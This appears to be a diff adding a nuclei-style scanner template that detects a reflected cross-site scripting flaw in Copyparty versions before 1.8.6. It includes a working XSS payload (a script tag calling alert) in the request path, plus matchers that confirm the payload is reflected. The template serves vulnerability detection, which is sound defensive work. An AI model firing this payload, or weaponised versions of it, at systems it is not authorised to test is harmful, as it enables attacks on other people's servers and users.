@@ -1,0 +1,36 @@
+id: copyparty-xss
+name: Copyparty v1.8.6 - Cross-Site Scripting
+author: theamanrawat
+severity: medium
+description: Copyparty is a portable file server. Versions prior to 1.8.6 are subject to a reflected cross-site scripting (XSS) Attack. The vulnerability in the application's web interface could allow an attacker to execute malicious javascript code by tricking users into accessing a malicious link.
+tags:
+- copyparty
+- xss
+- vuln
+- nuclei
+references:
+- https://github.com/9001/copyparty/security/advisories/GHSA-cw7j-v52w-fp5r
+info:
+  cwe-id: CWE-80
+  remediation: Upgrade to the latest version to mitigate this vulnerability.
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?hc=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <a href="/"><script>alert(document.domain)</script>
+    - choose your OS
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
